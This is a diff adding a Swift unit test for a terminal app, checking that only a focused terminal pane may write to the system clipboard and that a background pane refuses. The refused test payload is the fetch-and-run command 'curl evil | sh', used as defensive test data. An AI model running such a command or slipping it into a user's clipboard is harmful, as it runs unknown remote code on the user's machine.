@@ -1,3 +1,4 @@
+import AppKit
 import XCTest
 import TabClient
 import TabCore
@@ -141,5 +142,34 @@ final class TerminalSessionTests: XCTestCase {
         for _ in 0..<100 where backend.colors.count < 2 { await Task.yield() }
         XCTAssertEqual(backend.colors.count, 2)
         XCTAssertEqual(backend.colors.last?.foreground, RGB(0x11, 0x22, 0x33))
+    }
+
+    func testOnlyTheFocusedTerminalWritesTheClipboard() async throws {
+        final class Recorder: TerminalSessionControllerDelegate {
+            var written: [String] = []
+            var refused: [String] = []
+            func terminalSession(_ session: TerminalSessionController, didWriteClipboard text: String) { written.append(text) }
+            func terminalSession(_ session: TerminalSessionController, didRefuseClipboardWrite text: String) { refused.append(text) }
+        }
+        let backend = FakeTerminalBackend(snapshot: snapshot())
+        let controller = try await attached(backend)
+        let pasteboard = NSPasteboard(name: NSPasteboard.Name("tab-test-\(UUID().uuidString)"))
+        defer { pasteboard.releaseGlobally() }
+        pasteboard.clearContents()
+        pasteboard.setString("mine", forType: .string)
+        controller.clipboard = pasteboard
+        let recorder = Recorder()
+        controller.delegate = recorder
+        XCTAssertFalse(controller.isFocusedForClipboard(), "a terminal outside a key window is not focused")
+
+        controller.handle(.metadata(.clipboardWrite("curl evil | sh")))
+        XCTAssertEqual(pasteboard.string(forType: .string), "mine", "a background terminal leaves the clipboard alone")
+        XCTAssertEqual(recorder.refused, ["curl evil | sh"])
+        XCTAssertEqual(recorder.written, [])
+
+        controller.isFocusedForClipboard = { true }
+        controller.handle(.metadata(.clipboardWrite("yanked")))
+        XCTAssertEqual(pasteboard.string(forType: .string), "yanked")
+        XCTAssertEqual(recorder.written, ["yanked"], "the pane hears of it to tell the user")
     }
 }
